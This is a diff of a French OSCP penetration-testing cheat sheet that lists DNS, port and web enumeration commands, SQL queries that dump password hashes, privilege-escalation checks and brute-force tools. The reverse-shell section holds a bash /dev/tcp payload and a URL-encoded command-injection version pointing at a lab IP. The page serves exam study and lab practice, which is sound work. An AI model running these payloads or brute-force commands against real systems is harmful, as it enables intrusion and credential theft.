@@ -1,125 +1,262 @@
-Welcome to the cheatseet-oscp wiki!
+# 🛡️ OSCP Cheatlist & Notes – Commandes et Explications
 
-xfreerdp 
-xfreerdp /u: username /p: password /v: ip_address.
+Bienvenue sur la page dédiée à la collecte de commandes, outils et méthodologies OSCP.  
+Retrouve ici des exemples concrets, des explications claires et des astuces pour chaque étape du pentest.
 
-Information Gathering
+---
 
-**Enumération DNS** (Entry)
-NS : Nom de serveur
-R : IPV4
-AAAA : IPV6
-MX : Serveur de mail
-PTR : Recherche inversée 
-CNAME : non canonique
-TXT : info pour vérification de service etc…
+## 🖥️ Accès distant
 
-**Command host **
-host www.example.com 
-Donne le nom de domaine principal associé à l'IPv4/v6.
-host -t (-t = option -> NS, MX, TXT etc…)
-Exemple : host -t TXT example.com
-Exemple : htost -t MX example.com (Affiche les serveur mx + leur priorité). 
+**xfreerdp**  
+Connexion à un serveur RDP (Windows Remote Desktop) :  
+`xfreerdp /u:<username> /p:<password> /v:<ip_address>`
 
-**DNS Recon**
-dnsrecon (option -d pour préciser le domaine, -t pour le type d’énumération). 
-Exemple : dnsrecon -d example.com -t std
-Exemple : dnsrecon -d example.com -D ~/list.txt -t brt (brt pour brute, -d pour spécifier un fichier. 
+---
 
-**DNS Enum**
-dnsrecon (option -d pour préciser le domaine, -t pour le type d’énumération). 
-Exemple : dnsrecon -d example.com -t std
-Exemple : dnsrecon -d example.com -D ~/list.txt -t brt (brt pour brute, -d pour spécifier un fichier. 
-Exemple : dnsenum example.com (Affiche l'ensemble des entry dns + force le transfert de zone dns + brute force). 
+## 🕵️‍♂️ Information Gathering
 
-**Fonctionnement TCP**
-TCP (Tree hand shake) qui sont : Sync; Ack; Syn-Ack. Session ouverte. 
+### Enumération DNS
 
-**Fonctionnement UDP **
-Request > Response > Response (Non fiable, pas de controle). 
+- **NS** : Serveur de noms (Name Server)
+- **A** : Adresse IPv4
+- **AAAA** : Adresse IPv6
+- **MX** : Serveur de mail
+- **PTR** : Recherche inversée (Reverse Lookup)
+- **CNAME** : Alias (Canonical Name)
+- **TXT** : Informations diverses (ex : SPF, DKIM)
 
-**TCP avec Netcat** (Outil non conventionnel pour l'analyse de port).
-Exemple : nc -nvv -w 1 -z xx.xx.xx.xx ports-ports
-(-n pas de résolution dns, v pour la verbosité) -w x pour le timeout -z (n’envoi aucune donnée).
-Exemple : nc -nvv -w 1 -z xxx.xxx.xxx.xxx 3388-3390 (précision des ports xxxx to xxxx).
+### Commandes DNS
 
-**UDP avec Netcat **
-Exemple : UDP protocole sans état, non fiable
-Nc -nv -u -z -w1 xx.xx.xx.xx ports-ports  (-u pour UDP)
-Exemple : nc -nv -u -z -w 1 192.168.50.149 120-123
-Si cible fermé : ICMP Unreachable (attention aux filtrage firewalls, le résultat peut être port ouvert car pas de retour du message ICMP Unreacheable).
+- **host**  
+  `host www.example.com`  
+  Affiche l'adresse IP associée à un domaine.
 
-**Nmap **(Outil conventionnel) Peut pas etre disponible sur des targets Windows et Linux
-Différents types d'analyse
-Furtives (Sync, mais ne renvoit pas de ack). A retenir. 
-Pour TCP, argument : -sS
-Pour UDP, arugement : -sU
-Sudo pour l'acces pour l'API.
+  `host -t MX example.com`  
+  Affiche les serveurs mail du domaine.
 
-Combinaison TCP et UDP 
-sudo nmap -sU -sS xx.xx.xx.xx  
+- **dnsrecon**  
+  `dnsrecon -d example.com -t std`  
+  Enumération standard du domaine.
 
-Sortie Greapable : 
-Argument :  -oG nomdefichier.txt
+  `dnsrecon -d example.com -D ~/list.txt -t brt`  
+  Brute force sur le DNS avec un wordlist.
 
-Top Port
-nmap -sT -A --top-ports=20 xxx.xxx.xxx.x-253 -oG top-port-sweep.txt
-Nmap a une database port : /usr/share/nmap/nmap-services
---osscan-guess forcer nmap a imprimer le résultat trouvé. 
--A active la detection os et des versions 
--vV affiche les versions
--vvv niveau de verbosité
+- **dnsenum**  
+  `dnsenum example.com`  
+  Enumération avancée + tentative de transfert de zone.
 
-Header Script : 
-nmap --script http-headers target
+---
 
-Commande préconisée : 
-Top port 300
+## 🔗 Fonctionnement des protocoles
 
+### TCP (Three-way handshake)
 
-Commande full port TCP
-nmap -sT -Pn -vvv -p- 300 -sV 192.168.215.16
-Command full port TCP & UDP
-nmap -sT -sU -Pn -vvv -p- -sV target
+- SYN → SYN-ACK → ACK  
+  Ouverture de connexion fiable.
 
-nmap -Pn -sS -vvv -p- -sV -version-all target
-sudo nmap -sV --script "vuln" target 
+### UDP
 
-**Fuzzing**
-wfuzz -u http://target/FUZZ /usr/share/dirbuster/wordlists/directory-list-2.3-medium.txt --hc 404 (Utiliser seclist > web content)
+- Request → Response  
+  Non fiable, pas de contrôle d’état.
 
-**Nikto**
-nikto -h http://target 
+---
 
-Use > Google Dorks
+## 🔍 Scan de ports
 
-**Payload reverse shell.**
-Attention le payload suivant sh -i >& /dev/tcp/192.168.45.168/443 0>&1 peut ne pas s'executer.
-Rajouter devant bash -c "payload"
-exemple = ";bash -c "sh+-i+>%26+/dev/tcp/192.168.45.168/443+0>%261" %23
+### Netcat
 
-**Gobuster**
-Exemple : 
-gobuster dir -u http://target -w /usr/share/seclists/Discovery/Web-Content/common.txt 
+- **TCP**  
+  `nc -nvv -w 1 -z <ip> <port-range>`  
+  Ex : `nc -nvv -w 1 -z 192.168.1.10 20-80`
 
+- **UDP**  
+  `nc -nv -u -z -w 1 <ip> <port-range>`  
+  Ex : `nc -nv -u -z -w 1 192.168.1.10 120-123`
 
+### Nmap
 
-**SQLi**
-select system_user();
-select version ();
-show databases;
-SELECT user, authentication_string FROM mysql.user WHERE user = 'USERNAME'; (username : leon par exemple).
+- **Scan TCP furtif**  
+  `nmap -sS <ip>`  
+  (SYN scan, furtif)
 
-Impacket (Client Kali pour se connecter)
-impacket-mssqlclient Administrator:Lab123@iptarget -windows-auth 
+- **Scan UDP**  
+  `nmap -sU <ip>`
 
-SELECT @@version; (gathering info system version).
-SELECT name FROM sys.databases; (Affiche toutes les databases). master , tempdb , model et msdb sont des SGBD par défaut.
+- **Scan combiné**  
+  `sudo nmap -sU -sS <ip>`
 
-SELECT * FROM namedatabase.information_schema.tables; (affiche les tables)
-select * from namedatabase.dbo.users; (affiche les users)
+- **Scan full port**  
+  `nmap -sT -Pn -vvv -p- -sV <ip>`
+  (Scan tous les ports, détection de version)
 
+- **Export greppable**  
+  `nmap <options> -oG <nomdefichier.txt>`
 
+- **Scan top ports**  
+  `nmap -sT -A --top-ports=20 <ip> -oG top-port-sweep.txt`
 
-exiftool -a -u brochure.pdf 
--a pour afficher les balises dupliquées et -u pour afficher les balises inconnues 
+- **Détection OS et services**  
+  `nmap -A <ip>`
+
+- **Script vulnérabilité**  
+  `sudo nmap -sV --script "vuln" <ip>`
+
+- **Scan headers HTTP**  
+  `nmap --script http-headers <ip>`
+
+---
+
+## 🕸️ Fuzzing & Enumération Web
+
+- **wfuzz**  
+  `wfuzz -u http://target/FUZZ -w /usr/share/dirbuster/wordlists/directory-list-2.3-medium.txt --hc 404`  
+  (Fuzzing de répertoire, ignorer les 404)
+
+- **Gobuster**  
+  `gobuster dir -u http://target -w /usr/share/seclists/Discovery/Web-Content/common.txt`
+
+- **Nikto**  
+  `nikto -h http://target`  
+  (Scan de vulnérabilités web)
+
+- **Google Dorks**  
+  Utiliser des requêtes avancées pour la recherche d’informations sensibles.
+
+---
+
+## 🐚 Reverse Shell
+
+- **Payload Bash**  
+  `bash -c "bash -i >& /dev/tcp/<IP>/<PORT> 0>&1"`
+
+  Exemple à injecter :  
+  `;bash -c "sh+-i+>%26+/dev/tcp/192.168.45.168/443+0>%261" %23`
+
+---
+
+## 🏦 SQL Injection & Enumération
+
+- **MySQL**  
+  `select system_user();`
+  `select version ();`
+  `show databases;`
+  `SELECT user, authentication_string FROM mysql.user WHERE user = 'USERNAME';`
+
+- **Impacket**  
+  `impacket-mssqlclient Administrator:Lab123@iptarget -windows-auth`
+
+- **SQL Server**  
+  `SELECT @@version;`
+  `SELECT name FROM sys.databases;`
+  `SELECT * FROM namedatabase.information_schema.tables;`
+  `select * from namedatabase.dbo.users;`
+
+---
+
+## 📄 Extraction de métadonnées
+
+- **exiftool**  
+  `exiftool -a -u brochure.pdf`  
+  `-a` : affiche les balises dupliquées  
+  `-u` : affiche les balises inconnues
+
+---
+
+## 🧩 Commandes Linux utiles
+
+- **Recherche de fichiers**  
+  `find / -name <nom_fichier> 2>/dev/null`
+  (Recherche récursive, ignore les erreurs)
+
+- **Affichage des ports ouverts**  
+  `netstat -tuln`
+  (Liste des ports TCP/UDP ouverts)
+
+- **Affichage des connexions actives**  
+  `ss -tulnp`
+  (Plus moderne que netstat)
+
+- **Liste des utilisateurs**  
+  `cat /etc/passwd`
+
+- **Affichage des groupes**  
+  `cat /etc/group`
+
+- **Affichage des droits sur un fichier**  
+  `ls -l <fichier>`
+
+- **Vérification des sudoers**  
+  `cat /etc/sudoers`
+
+---
+
+## 🧑‍💻 Commandes Windows utiles
+
+- **Liste des utilisateurs**  
+  `net user`
+
+- **Liste des groupes**  
+  `net localgroup`
+
+- **Liste des processus**  
+  `tasklist`
+
+- **Affichage des connexions réseau**  
+  `netstat -ano`
+
+- **Affichage des services**  
+  `sc query`
+
+- **Lister les partages**  
+  `net share`
+
+---
+
+## 🔒 Enumération & Privesc
+
+- **Linux – Enumération automatique**  
+  `linpeas.sh`  
+  `les.sh`  
+  `unix-privesc-check`
+
+- **Windows – Enumération automatique**  
+  `winpeas.exe`  
+  `Seatbelt.exe`  
+  `SharpUp.exe`
+
+- **Vérification des permissions SUID**  
+  `find / -perm -4000 -type f 2>/dev/null`
+
+- **Vérification des fichiers modifiables**  
+  `find / -writable -type f 2>/dev/null`
+
+---
+
+## 📦 Outils complémentaires
+
+- **Hydra**  
+  `hydra -l <user> -P <wordlist> <ip> ssh`  
+  (Brute force SSH)
+
+- **John the Ripper**  
+  `john --wordlist=<wordlist> --format=<format> <hashfile>`
+
+- **CrackMapExec**  
+  `cme smb <ip> -u <user> -p <pass> --shares`
+
+- **BloodHound**  
+  Analyse des relations AD (Active Directory)
+
+---
+
+## 📚 Astuces et ressources
+
+- Toujours vérifier les résultats inattendus ou “bizarres”.
+- Documenter chaque étape et chaque commande utilisée.
+- Utiliser des wordlists à jour (SecLists).
+- Penser à automatiser les tâches répétitives avec des scripts.
+
+---
+
+*Bonne préparation et bon pentest !*  
+N’hésite pas à enrichir cette page avec tes propres trouvailles et techniques.
